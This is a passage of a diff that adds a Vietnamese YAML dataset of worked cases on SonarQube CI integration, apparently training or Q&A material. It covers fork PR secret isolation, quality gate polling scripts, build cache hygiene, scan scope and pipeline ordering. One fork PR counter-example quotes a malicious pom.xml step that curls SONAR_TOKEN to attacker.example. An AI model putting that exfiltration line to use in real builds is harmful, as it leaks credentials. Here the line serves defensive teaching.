+            1. Trường hợp nhánh `main` vừa có thêm commit mới trong khi PR #123 chưa rebase: nếu CI checkout `refs/pull/123/merge` (GitHub merge commit giữa HEAD của PR và HEAD mới nhất của `main`), xung đột tiềm ẩn hoặc thay đổi tương tác với commit mới trên `main` cũng được phát hiện ngay tại lần chạy PR Analysis.
+            2. Tuyệt đối không truyền đồng thời `sonar.branch.name` và `sonar.pullrequest.key` trong cùng một lệnh `sonar:sonar` (scanner sẽ báo lỗi cấu hình xung đột).
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        situation: "Một contributor từ fork mở pull request nhưng job phân tích cần token bí mật nên không chạy; nhóm phải thiết kế cách kiểm tra thay đổi từ cộng tác viên bên ngoài mà vẫn bảo vệ thông tin xác thực."
+        resolve: "Không cấp token phân tích có quyền ghi trực tiếp cho workflow chạy mã nguồn chưa kiểm duyệt từ fork (`pull_request` không có secrets hoặc chạy công cụ quét cục bộ/SARIF ở chế độ chỉ đọc không cần secret), hoặc áp dụng mô hình hai bước an toàn (`pull_request_target` chỉ chạy sau khi maintainer duyệt nhãn an toàn và checkout có kiểm soát, hoặc chạy test/coverage ở bước an toàn rồi tách bước upload báo cáo riêng chỉ dùng artifact)."
+        knowledge: "Các nền tảng CI mặc định ẩn secrets khỏi PR từ fork để ngăn attacker sửa script build nhằm đánh cắp token; thiết kế pipeline an toàn phải tách rời pha chạy mã từ fork khỏi pha dùng credentials gửi báo cáo lên máy chủ phân tích."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Khi PR đến từ repository fork bên ngoài, GitHub Actions/GitLab CI mặc định cấp `GITHUB_TOKEN` chỉ đọc và **không truyền `secrets.SONAR_TOKEN`** vào workflow `pull_request`. Nếu nhóm sửa vội bằng cách đổi trigger thành `pull_request_target` và `actions/checkout` mã của PR fork rồi chạy `mvn test sonar:sonar`, kẻ tấn công có thể mở PR sửa `pom.xml` để in `env` ra log hoặc gửi `SONAR_TOKEN` ra server ngoài!
+          - **Phản ví dụ lỗi:** Một PR fork sửa `pom.xml` thêm plugin `exec-maven-plugin` chạy `curl -d "$SONAR_TOKEN" https://attacker.example`. Nếu chạy dưới `pull_request_target` có secrets, token có quyền quét/ghi toàn bộ dự án bị lộ tức thì; ngược lại nếu giữ `pull_request` bình thường, job `sonar:sonar` chết với lỗi `401 Unauthorized` vì `SONAR_TOKEN` rỗng.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Kiến trúc 2 pha an toàn cho Fork PR)
+
+          Tách hoàn toàn pha chạy mã không tin cậy (không có secrets, tạo báo cáo tĩnh cục bộ/SARIF/JaCoCo) khỏi pha kiểm tra và phản hồi ở ngữ cảnh an toàn:
+
+          ```yaml
+          # Pha 1: .github/workflows/fork-pr-verify.yml
+          # Chay trong sandbox khong co secrets.SONAR_TOKEN; tuyet doi an toan truoc ma doc trong pom.xml/test
+          name: Fork PR Local Quality Check
+          on:
+            pull_request:
+              branches: [ main ]
+
+          jobs:
+            local-checks:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@v4
+                  with:
+                    fetch-depth: 0
+
+                - uses: actions/setup-java@v4
+                  with:
+                    distribution: temurin
+                    java-version: '21'
+
+                # Chay build, unit test, Spotless/Checkstyle/PMD cuc bo (0 secrets needed)
+                - name: Run Local Tests, Coverage & Static Rules
+                  run: mvn clean verify
+
+                # Luu thong tin PR & coverage/test report thanh artifact chi doc de pha sau xu ly neu can
+                - name: Save PR Metadata & Local Reports
+                  if: always()
+                  run: |
+                    mkdir -p pr-artifacts
+                    echo "${{ github.event.pull_request.number }}" > pr-artifacts/pr_number.txt
+                    cp target/site/jacoco/jacoco.xml pr-artifacts/jacoco.xml || true
+                - uses: actions/upload-artifact@v4
+                  with:
+                    name: pr-quality-bundle
+                    path: pr-artifacts/
+          ```
+
+          ```yaml
+          # Pha 2: .github/workflows/fork-pr-maintainer-gate.yml
+          # Chi chay SonarQube khi Maintainer da review code va gan nhan 'safe-to-scan' (hoac dung workflow_run khong thuc thi code fork)
+          name: Maintainer Approved Sonar Scan
+          on:
+            pull_request_target:
+              types: [ labeled ]
+
+          jobs:
+            approved-scan:
+              # Chi chay khi nhan la 'safe-to-scan' va co maintainer kich hoat
+              if: github.event.label.name == 'safe-to-scan'
+              runs-on: ubuntu-latest
+              steps:
+                # Chi sau khi maintainer da kiem tra pom.xml/.github/workflows khong bi cai cam moi checkout PR HEAD
+                - uses: actions/checkout@v4
+                  with:
+                    ref: ${{ github.event.pull_request.head.sha }}
+                    fetch-depth: 0
+
+                - uses: actions/setup-java@v4
+                  with:
+                    distribution: temurin
+                    java-version: '21'
+
+                - name: Run SonarQube PR Scan with Secret Token
+                  env:
+                    SONAR_TOKEN: ${{ secrets.SONAR_TOKEN }}
+                  run: |
+                    mvn clean verify sonar:sonar \
+                      -Dsonar.host.url=https://sonarqube.internal \
+                      -Dsonar.pullrequest.key="${{ github.event.pull_request.number }}" \
+                      -Dsonar.pullrequest.branch="${{ github.event.pull_request.head.ref }}" \
+                      -Dsonar.pullrequest.base="${{ github.event.pull_request.base.ref }}"
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm chứng cô lập secret và luồng duyệt nhãn:**
+            1. Mở một PR thử từ tài khoản/fork ngoài mà **chưa** gắn nhãn `safe-to-scan`: xác nhận Pha 1 (`local-checks`) chạy pass unit test + checkstyle cục bộ và `env` hoàn toàn không chứa `SONAR_TOKEN`, đồng thời Pha 2 không tự kích hoạt.
+            2. Kiểm tra diff của `pom.xml`, `build.gradle`, `.github/` trước khi gắn nhãn `safe-to-scan` để kích hoạt Pha 2.
+          - **Case biên thực hành:**
+            1. Nếu contributor đẩy thêm commit mới *sau khi* nhãn `safe-to-scan` đã được gắn: bổ sung job tự động gỡ nhãn `safe-to-scan` ở sự kiện `pull_request_target: synchronize` để tránh commit mới chứa mã độc tự động chạy lại với quyền secret cũ.
+            2. Cân nhắc dùng bộ quét mã nguồn mở tạo file SARIF trực tiếp trên `pull_request` (như Semgrep/SpotBugs/Checkstyle) rồi đăng tải lên GitHub Code Scanning bằng `workflow_run` để không cần checkout lại mã fork trong workflow có secret.
+        readmeRelated:
+          anchorList: []
+  - groupID: 5
+    groupName: "Tích hợp pipeline CI, phạm vi quét và tính nhất quán dữ liệu"
+    cases:
+      - index: 0
+        situation: "Quality gate liên tục thất bại do máy chủ phân tích không phản hồi vào giờ cao điểm, dù bản thân mã nguồn không thay đổi; nhóm cần phân biệt sự cố hạ tầng với vi phạm quy tắc chất lượng trong quy trình merge."
+        resolve: "Tách mã thoát và thông báo trạng thái trong CI giữa lỗi chất lượng (`QUALITY_GATE_FAILED` / `ERROR` từ báo cáo phân tích) với lỗi hạ tầng/timeout (`5xx`, mất kết nối, `sonar.qualitygate.wait=true` hết thời gian chờ background task), cấu hình retry có backoff cho bước gọi API hoặc tăng năng lực Compute Engine trên server phân tích, và thiết kế quy trình ngoại lệ có ghi log phê duyệt của Tech Lead khi server phân tích bảo trì."
+        knowledge: "Quá trình đánh giá chất lượng gồm hai pha: scanner phân tích gửi báo cáo và Compute Engine phía server xử lý tính toán Quality Gate bất đồng bộ; đánh đồng lỗi kết nối hạ tầng với lỗi mã nguồn làm gián đoạn năng suất phát hành."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Scanner truyền `-Dsonar.qualitygate.wait=true` với timeout mặc định (300s) nhưng Compute Engine phía server bị nghẽn hàng đợi lúc giờ cao điểm (hoặc trả HTTP `502`/`504`). Pipeline CI chỉ kiểm tra `exit code != 0` nên gộp chung lỗi mạng/timeout với lỗi chất lượng mã nguồn (`Quality Gate: ERROR`).
+          - **Phản ví dụ lỗi:** Một PR sửa 1 dòng config không liên quan tới logic bị đánh dấu đỏ chót với thông báo mơ hồ `Quality Gate step failed`. Nhóm tưởng mã có lỗi, mất 2 giờ debug trong khi thực chất báo cáo nằm trong hàng đợi Compute Engine `PENDING` 8 phút mới xử lý xong và kết quả là `OK`.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Resilient Quality Gate Poller tách mã thoát Hạ tầng vs Chất lượng)
+
+          Script Bash chuẩn cho bước CI tách bạch rõ 3 trạng thái thoát (`0 = PASS`, `2 = QUALITY_GATE_FAILED`, `3 = INFRA_UNAVAILABLE_RETRY_EXHAUSTED`):
+
+          ```bash
+          #!/usr/bin/env bash
+          # scripts/wait-quality-gate.sh - Tach biet loi chat luong (exit 2) va loi ha tang (exit 3)
+          set -euo pipefail
+
+          REPORT_TASK_FILE="${1:-target/sonar/report-task.txt}"
+          MAX_ATTEMPTS="${2:-12}"       # 12 lan * backoff ~ 3-4 phut
+          SLEEP_SEC=5
+
+          if [ ! -f "${REPORT_TASK_FILE}" ]; then
+            echo "INFRA_ERROR: Khong tim thay ${REPORT_TASK_FILE}" >&2
+            exit 3
+          fi
+
+          CE_TASK_URL=$(grep '^ceTaskUrl=' "${REPORT_TASK_FILE}" | cut -d'=' -f2-)
+          SERVER_URL=$(grep '^serverUrl=' "${REPORT_TASK_FILE}" | cut -d'=' -f2-)
+
+          ANALYSIS_ID=""
+          for attempt in $(seq 1 "${MAX_ATTEMPTS}"); do
+            HTTP_RES=$(curl -sS -w "\n%{http_code}" -u "${SONAR_TOKEN}:" "${CE_TASK_URL}" || printf "\n000")
+            HTTP_CODE=$(echo "${HTTP_RES}" | tail -n1)
+            BODY=$(echo "${HTTP_RES}" | sed '$d')
+
+            if [ "${HTTP_CODE}" -ge 500 ] || [ "${HTTP_CODE}" = "000" ]; then
+              echo "Attempt ${attempt}: Server/network error (HTTP ${HTTP_CODE}), retrying in ${SLEEP_SEC}s..."
+              sleep "${SLEEP_SEC}"
+              SLEEP_SEC=$(( SLEEP_SEC < 30 ? SLEEP_SEC * 2 : 30 ))
+              continue
+            fi
+
+            STATUS=$(echo "${BODY}" | jq -r '.task.status')
+            if [ "${STATUS}" = "SUCCESS" ]; then
+              ANALYSIS_ID=$(echo "${BODY}" | jq -r '.task.analysisId')
+              break
+            elif [ "${STATUS}" = "FAILED" ] || [ "${STATUS}" = "CANCELED" ]; then
+              echo "INFRA_ERROR: Compute Engine task ${STATUS}" >&2
+              exit 3
+            fi
+
+            echo "Attempt ${attempt}: Compute Engine status=${STATUS}, waiting ${SLEEP_SEC}s..."
+            sleep "${SLEEP_SEC}"
+          done
+
+          if [ -z "${ANALYSIS_ID}" ]; then
+            echo "INFRA_TIMEOUT: Qua thoi gian cho Compute Engine hoac server khong phan hoi" >&2
+            exit 3
+          fi
+
+          QG_JSON=$(curl -sS -u "${SONAR_TOKEN}:" "${SERVER_URL}/api/qualitygates/project_status?analysisId=${ANALYSIS_ID}")
+          QG_STATUS=$(echo "${QG_JSON}" | jq -r '.projectStatus.status')
+          echo "Quality Gate status=${QG_STATUS}"
+
+          if [ "${QG_STATUS}" = "OK" ] || [ "${QG_STATUS}" = "WARN" ]; then
+            exit 0
+          else
+            echo "QUALITY_GATE_FAILED: Ma nguon khong dat nguong chat luong!" >&2
+            echo "${QG_JSON}" | jq '.projectStatus.conditions'
+            exit 2
+          fi
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy scanner tách bước và kiểm tra xử lý mã thoát trong CI:**
+            ```bash
+            mvn sonar:sonar -Dsonar.host.url=https://sonarqube.internal -Dsonar.qualitygate.wait=false
+            set +e
+            bash scripts/wait-quality-gate.sh target/sonar/report-task.txt 12
+            RC=$?
+            set -e
+            # RC=2 -> chan merge vi chat luong; RC=3 -> gui canh bao Ops/Platform & cho phep Tech Lead bypass co audit log
+            ```
+          - **Case biên thực hành:**
+            1. Giả lập server trả HTTP `503` (trỏ `ceTaskUrl` tới mock endpoint trả `503`): xác minh script thực hiện exponential backoff (`5s -> 10s -> 20s -> 30s`) và trả về `exit 3` (`INFRA_TIMEOUT`), không báo nhầm là lỗi code.
+            2. Theo dõi độ dài hàng đợi `/api/ce/activity_status` trên Prometheus/Grafana để chủ động tăng số Compute Engine workers (`sonar.ce.workerCount`) khi queue > 10 tasks vào giờ cao điểm.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Một pipeline tái sử dụng thư mục build cũ để tiết kiệm thời gian khiến lần quét sau ghi nhận issues đã được sửa; nhóm cần điều tra tính nhất quán giữa commit được quét, artifact và bộ nhớ đệm."
+        resolve: "Bảo đảm mỗi lượt chạy CI thực hiện trên workspace sạch cho `build`/`report` (hoặc chạy `mvn clean test` / `gradle clean test` tạo mới toàn bộ bytecode `.class` và tệp `jacoco.xml`), tách biệt thư mục cache phụ thuộc (`.m2`, `.gradle/caches`) khỏi thư mục sản phẩm biên dịch (`target/`, `build/`) và gắn rõ commit SHA (`sonar.scm.revision`) vào metadata mỗi lần quét."
+        knowledge: "Các rule phân tích bytecode Java và báo cáo coverage đọc trực tiếp từ thư mục `target/classes` và báo cáo test; tái sử dụng thư mục build cũ còn sót lớp hoặc báo cáo từ commit trước sẽ làm scanner phân tích nhầm mã cũ."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Pipeline CI cấu hình cache toàn bộ workspace (hoặc cache cả `target/` / `build/`) trên self-hosted runner nhằm rút ngắn thời gian biên dịch. Khi một tệp Java bị xóa hoặc di chuyển, hoặc một bản vá xóa phương thức lỗi, tệp `.class` cũ và tệp `jacoco.xml` cũ từ lần build trước vẫn nằm lại trong `target/classes`.
+          - **Phản ví dụ lỗi:** Commit `a1b2c3d` đã xóa lớp `UnsafeLegacyHelper.java` và sửa `pom.xml`, nhưng runner tái sử dụng `target/classes/com/acme/UnsafeLegacyHelper.class` từ commit trước. Kết quả là Bytecode sensor của Java analyzer tiếp tục báo issue trên file không còn tồn tại ở HEAD, hoặc đọc nhầm `jacoco.xml` cũ gây sai lệch coverage.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Before -> After CI Cache Separation)
+
+          ```yaml
+          # .github/workflows/ci-clean-artifacts.yml
+          # BEFORE (Loi): Cache ca workspace hoac target/ -> con sot .class va jacoco.xml cu
+          # AFTER  (Chuan): Chi cache dependency ngoai (~/.m2/repository), luon clean target/ va gan revision SHA
+
+          name: Clean Build and Consistent Inspection
+          on:
+            pull_request:
+              branches: [ main ]
+
+          jobs:
+            build-and-scan:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@v4
+                  with:
+                    fetch-depth: 0
+                    clean: true
+
+                - uses: actions/setup-java@v4
+                  with:
+                    distribution: temurin
+                    java-version: '21'
+                    # Chi cache thu vien ben ngoai (~/.m2), TUYET DOI KHONG cache target/ hay build/
+                    cache: maven
+
+                - name: Clean build outputs and run tests
+                  run: mvn clean verify
+
+                - name: Verify compiled classes match current source tree (no stale class files)
+                  run: |
+                    echo "Scanning commit SHA: ${{ github.sha }}"
+                    test -d target/classes
+                    test -s target/site/jacoco/jacoco.xml
+
+                - name: Run SonarScanner pinned to exact Git commit SHA
+                  env:
+                    SONAR_TOKEN: ${{ secrets.SONAR_TOKEN }}
+                  run: |
+                    mvn sonar:sonar \
+                      -Dsonar.host.url=https://sonarqube.internal \
+                      -Dsonar.scm.revision="${{ github.sha }}" \
+                      -Dsonar.projectVersion="${{ github.run_number }}-${{ github.sha }}"
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm chứng trên self-hosted runner và server metadata:**
+            ```bash
+            # Kiem tra xem tren runner co tep .class nao khong co file .java nguon tuong ung khong
+            find target/classes -name '*.class' | head -n 20
+            # Doi chieu revision duoc luu tren SonarQube server khop voi commit SHA cua PR:
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/project_analyses/search?project=my-service&ps=5" \
+              | jq '.analyses[] | {date, revision, projectVersion}'
+            ```
+          - **Case biên thực hành:**
+            1. Với Gradle, tránh lỗi cache tương tự khi dùng `--build-cache` bằng cách bảo đảm task `clean` xóa `build/` trước khi chạy test nếu phát hiện đổi nhánh trên self-hosted runner, và kiểm tra `jacocoTestReport` luôn chạy lại khi đầu vào thay đổi.
+            2. Nếu dùng Docker build layer cache cho CI, tuyệt đối tách `RUN mvn dependency:go-offline` (cache dependencies) khỏi bước `COPY src ./src && RUN mvn clean verify`.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Trong kho mã Java có thư mục mã sản xuất, kiểm thử, migration và tệp sinh tự động; cấu hình phạm vi quét đưa nhầm tệp test vào mã sản xuất, làm sai coverage và tỷ lệ duplication."
+        resolve: "Khai báo tường minh và tách bạch `sonar.sources` (chỉ chứa `src/main/java`, mã sản xuất thực sự) với `sonar.tests` (chứa `src/test/java`), cấu hình `sonar.exclusions` cho script migration SQL/tệp sinh tự động và kiểm tra nhật ký chạy scanner (danh sách file được đánh chỉ mục là Main vs Test) để xác nhận không còn tệp test nào bị tính vào mẫu số coverage."
+        knowledge: "Tệp nằm trong `sonar.sources` được tính vào tổng số dòng cần phủ test (coverage denominator) và áp dụng toàn bộ rule sản xuất, trong khi tệp ở `sonar.tests` chỉ áp dụng tập rule chuyên biệt cho kiểm thử."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Người cấu hình đặt `sonar.sources=.` (hoặc `sonar.sources=src`) mà không tách `sonar.tests`. Hậu quả là toàn bộ `src/test/java`, tệp tích hợp, thư mục `db/migration/*.sql` và `target/generated-sources/**` bị phân loại thành **Main Sources** (mã sản xuất).
+          - **Phản ví dụ lỗi:** Kho mã có 10.000 dòng mã sản xuất (phủ 85%) và 12.000 dòng mã test (không tự viết test cho mã test nên coverage = 0%). Khi `src/test/java` lọt vào `sonar.sources`, mẫu số coverage tăng từ 10.000 lên 22.000 dòng, khiến coverage tụt thảm hại xuống `38.6%` (`8.500 / 22.000`), đồng thời các đoạn setup dữ liệu lặp lại trong test làm tỷ lệ duplication vọt lên `18%`.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Before -> After Scope Configuration + Log Verifier)
+
+          ```properties
+          # sonar-project.properties
+          # BEFORE (Sai): sonar.sources=src
+
+          # AFTER (Chuan): Tach bach Main Source, Test Source, Migration va Ma sinh tu dong
+          sonar.projectKey=inventory-service
+          sonar.sources=src/main/java
+          sonar.tests=src/test/java
+          sonar.java.binaries=target/classes
+          sonar.java.test.binaries=target/test-classes
+
+          # Loai tru script migration va ma sinh tu dong khoi pham vi tinh coverage/duplication ma nguon chinh
+          sonar.exclusions=target/generated-sources/**,src/main/resources/db/migration/**
+          sonar.cpd.exclusions=target/generated-sources/**
+          ```
+
+          ```bash
+          #!/usr/bin/env bash
+          # scripts/verify-indexed-scope.sh - Kiem tra phan loai Main vs Test tu log cua SonarScanner
+          set -euo pipefail
+
+          LOG_FILE="${1:-sonar-scan.log}"
+          mvn sonar:sonar -Dsonar.host.url=https://sonarqube.internal -X > "${LOG_FILE}" 2>&1
+
+          # Kiem tra khong co tep *Test.java nao bi danh chi muc la 'MAIN'
+          if grep -E "indexed with type 'MAIN'.*(Test|IT|Spec)\.java" "${LOG_FILE}"; then
+            echo "ERROR: Phat hien tep test bi quet nham vao sonar.sources (MAIN)!" >&2
+            exit 1
+          fi
+
+          echo "Thong ke so tep duoc danh chi muc:"
+          grep -E "files? indexed" "${LOG_FILE}" || true
+          echo "Scope separation check PASSED."
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm chứng danh sách file được đánh chỉ mục:**
+            ```bash
+            bash scripts/verify-indexed-scope.sh sonar-scan.log
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/measures/component?component=inventory-service&metricKeys=ncloc,lines_to_cover,coverage,duplicated_lines_density"
+            ```
+            Xác nhận `lines_to_cover` giảm về đúng kích thước của `src/main/java` và không chứa dòng nào từ `src/test/java` hay `db/migration`.
+          - **Case biên thực hành:**
+            1. Trường hợp dự án có thêm thư mục integration test riêng (`src/it/java`): nhớ bổ sung thành `sonar.tests=src/test/java,src/it/java` và `sonar.java.test.binaries=target/test-classes`.
+            2. Nếu script migration SQL cần được kiểm tra cú pháp/bảo mật SQL riêng, quét bằng công cụ chuyên dụng (như SQLFluff/Flyway validate) thay vì gộp chung vào mẫu số coverage của mã Java.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        situation: "Một dự án ngừng hiển thị cảnh báo vì lập trình viên thêm quy tắc loại trừ quá rộng cho thư mục dịch vụ; trong lần kiểm tra kế tiếp, lỗi nghiêm trọng ở chính thư mục đó không xuất hiện trên dashboard."
+        resolve: "Khôi phục ngay phạm vi quét cho thư mục dịch vụ đó, áp dụng bảo vệ tệp cấu hình phân tích (`sonar-project.properties`, `pom.xml`, workflow CI) bằng cơ chế `CODEOWNERS` yêu cầu Tech Lead hoặc nhóm Platform review mọi thay đổi về `exclusions`, và thiết lập cảnh báo tự động khi số dòng mã phân tích (`ncloc`) của một dự án đột ngột sụt giảm bất thường."
+        knowledge: "Thay đổi `sonar.exclusions` quá rộng vô hiệu hóa âm thầm toàn bộ cổng chất lượng mà vẫn báo Quality Gate xanh; cấu hình phạm vi quét phải được xem như mã kiểm soát bảo mật và giám sát biến động `ncloc`."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Một lập trình viên muốn tránh lỗi Quality Gate ở module thanh toán nên sửa `pom.xml` thêm `<sonar.exclusions>**/service/**</sonar.exclusions>`. Vì Quality Gate vẫn chạy bình thường trên phần mã còn lại (không có thay đổi lớn), cổng kiểm tra báo **PASSED (Xanh)** dù toàn bộ thư mục `service/` đã biến mất khỏi phạm vi kiểm tra!
+          - **Phản ví dụ lỗi:** Trong PR tiếp theo, một lỗ hổng SQL Injection và một bug rò rỉ kết nối DB được đưa vào `PaymentService.java`. Vì `**/service/**` đang bị loại trừ, scanner không quét tệp đó, Quality Gate xanh và mã lỗi đi thẳng lên production.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (CODEOWNERS Protection + Script phát hiện sụt giảm `ncloc`)
+
+          ```text
+          # .github/CODEOWNERS - Khoa quyen sua cau hinh pham vi quet & CI Quality Gate
+          /sonar-project.properties       @platform-quality-leads @tech-leads
+          /pom.xml                        @platform-quality-leads
+          /**/pom.xml                     @platform-quality-leads
+          /.github/workflows/             @platform-quality-leads
+          ```
+
+          ```python
+          #!/usr/bin/env python3
+          # scripts/check_ncloc_drop.py - Phat hien sut giam bat thuong dong ma quet (ncloc) do exclusion qua rong
+          import sys
+
+          def detect_suspicious_ncloc_drop(prev_ncloc: int, curr_ncloc: int, max_drop_ratio: float = 0.15) -> tuple[bool, str]:
+              if prev_ncloc <= 0:
+                  return False, "Khong co baseline ncloc truoc do"
+              drop_ratio = (prev_ncloc - curr_ncloc) / prev_ncloc
+              if drop_ratio > max_drop_ratio:
+                  return True, (
+                      f"ALERT: ncloc giam dot ngot {drop_ratio:.1%} "
+                      f"(tu {prev_ncloc} xuong {curr_ncloc}). Kiem tra ngay sonar.exclusions!"
+                  )
+              return False, f"OK: ncloc thay doi trong nguong an toan ({prev_ncloc} -> {curr_ncloc})"
+
+          if __name__ == "__main__":
+              # Mo phong truoc khi loai tru **/service/**: 24,000 dong; sau khi loai tru: 9,200 dong (giam 61.7%)
+              alert, msg = detect_suspicious_ncloc_drop(24000, 9200)
+              print(msg)
+              assert alert is True
+              ok_alert, ok_msg = detect_suspicious_ncloc_drop(24000, 23200)
+              print(ok_msg)
+              assert ok_alert is False
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm chứng script phát hiện sụt giảm `ncloc` và kiểm tra cấu hình thực tế trên API:**
+            ```bash
+            python3 scripts/check_ncloc_drop.py
+            # Truy van lich su ncloc 5 lan quet gan nhat tren SonarQube:
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/measures/search_history?component=payment-service&metrics=ncloc&ps=5"
+            ```
+          - **Case biên thực hành:**
+            1. Trường hợp nhóm thực sự tách một module lớn sang repository mới làm `ncloc` giảm 40% hợp lệ: Tech Lead đính kèm ticket tách repo trong PR sửa `CODEOWNERS` và ghi nhận mốc baseline mới.
+            2. Bật Branch Protection trên GitHub/GitLab yêu cầu `Require review from Code Owners` để không ai có thể tự duyệt PR sửa `sonar.exclusions` của chính mình.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        situation: "Một thư viện Java có nhiều bài kiểm thử tích hợp chạy trên pipeline riêng, nhưng chất lượng chỉ được quét trước khi pipeline ấy hoàn tất; chỉ số coverage thay đổi theo thời điểm chạy khiến các lần review thiếu tin cậy."
+        resolve: "Sắp xếp lại đồ thị phụ thuộc CI (pipeline DAG) sao cho bước phân tích scanner chỉ chạy sau khi cả job Unit Test lẫn job Integration Test đều hoàn tất và xuất artifact báo cáo coverage (`jacoco-ut.xml`, `jacoco-it.xml`), truyền đủ danh sách đường dẫn báo cáo cho scanner để hợp nhất đo lường nhất quán trong mỗi lần review."
+        knowledge: "Chạy phân tích trước khi các bộ test tích hợp kết thúc làm thiếu dữ liệu phủ mã của phần tích hợp và tạo số liệu trồi sụt phi tất định theo tốc độ chạy từng job."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Trong CI, hai workflow/job (`unit-test` và `integration-test`) chạy song song nhưng job `sonar-scan` chỉ khai báo phụ thuộc vào `unit-test` (hoặc trigger độc lập). Tùy vào tốc độ container hôm đó, đôi khi `integration-test` xong trước, đôi khi xong sau khiến dữ liệu `jacoco-it.xml` lúc có lúc không.
+          - **Phản ví dụ lỗi:** PR #88 chạy lúc 09:00 được ghi nhận `New Coverage = 84%` (nhờ IT xong kịp). Tác giả sửa 1 comment, chạy lại lúc 09:15 khi server runner bận nên IT chạy chậm hơn 40 giây; `sonar-scan` chạy sớm hơn và báo `New Coverage = 51% -> Quality Gate FAILED` dù code logic không đổi.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Pipeline DAG đồng bộ UT + IT trước khi quét)
+
+          ```yaml
+          # .github/workflows/ci-dag-unified-coverage.yml
+          name: Unified UT + IT Continuous Inspection
+          on:
+            pull_request:
+              branches: [ main ]
+
+          jobs:
+            unit-tests:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@v4
+                - uses: actions/setup-java@v4
+                  with: { distribution: temurin, java-version: '21', cache: maven }
+                - name: Run Unit Tests & emit jacoco-ut.xml
+                  run: |
+                    mvn clean test jacoco:report
+                    cp target/site/jacoco/jacoco.xml jacoco-ut.xml
+                - uses: actions/upload-artifact@v4
+                  with:
+                    name: coverage-ut
+                    path: jacoco-ut.xml
+
+            integration-tests:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@v4
+                - uses: actions/setup-java@v4
+                  with: { distribution: temurin, java-version: '21', cache: maven }
+                - name: Run Integration Tests (Failsafe) & emit jacoco-it.xml
+                  run: |
+                    mvn clean verify -DskipUnitTests jacoco:report-integration
+                    cp target/site/jacoco-it/jacoco.xml jacoco-it.xml
+                - uses: actions/upload-artifact@v4
+                  with:
+                    name: coverage-it
+                    path: jacoco-it.xml
+
+            sonar-inspection:
+              # Bat buoc doi CA unit-tests VA integration-tests hoan tat moi chay scanner!
+              needs: [ unit-tests, integration-tests ]
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@v4
+                  with:
+                    fetch-depth: 0
+                - uses: actions/setup-java@v4
+                  with: { distribution: temurin, java-version: '21', cache: maven }
+                - uses: actions/download-artifact@v4
+                  with: { name: coverage-ut, path: reports/ }
+                - uses: actions/download-artifact@v4
+                  with: { name: coverage-it, path: reports/ }
+                - name: Verify both coverage reports exist
+                  run: |
+                    test -s reports/jacoco-ut.xml
+                    test -s reports/jacoco-it.xml
+                - name: Compile & Run SonarScanner with merged UT + IT reports
+                  env:
+                    SONAR_TOKEN: ${{ secrets.SONAR_TOKEN }}
+                  run: |
+                    mvn test-compile sonar:sonar \
+                      -Dsonar.host.url=https://sonarqube.internal \
+                      -Dsonar.coverage.jacoco.xmlReportPaths=reports/jacoco-ut.xml,reports/jacoco-it.xml \
+                      -Dsonar.pullrequest.key="${{ github.event.pull_request.number }}" \
+                      -Dsonar.pullrequest.branch="${{ github.head_ref }}" \
+                      -Dsonar.pullrequest.base="${{ github.base_ref }}" \
+                      -Dsonar.qualitygate.wait=true
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm chứng tính tất định (determinism) của DAG và log gộp báo cáo:**
+            ```bash
+            # Chay local mo phong gop 2 bao cao UT + IT:
+            mvn sonar:sonar -Dsonar.coverage.jacoco.xmlReportPaths=reports/jacoco-ut.xml,reports/jacoco-it.xml -X \
+              | grep -E "Importing .* report\(s\)"
+            ```
+            Xác nhận scanner báo `Importing 2 report(s)` và số liệu `coverage` giống hệt nhau giữa mọi lần re-run cùng commit SHA.
+          - **Case biên thực hành:**
+            1. Thử thêm độ trễ `sleep 30` vào job `integration-tests`: xác nhận `sonar-inspection` chờ đủ 30 giây nhờ `needs: [unit-tests, integration-tests]` thay vì chạy sớm.
+            2. Nếu một nhánh IT thất bại (`integration-tests` failed), `sonar-inspection` sẽ không chạy tiếp để tránh ghi nhận báo cáo coverage thiếu hụt lên dashboard PR.
+        readmeRelated:
+          anchorList: []
+  - groupID: 6
+    groupName: "Áp dụng quality gate, hướng dẫn sửa lỗi và theo dõi xu hướng"
+    cases:
+      - index: 0
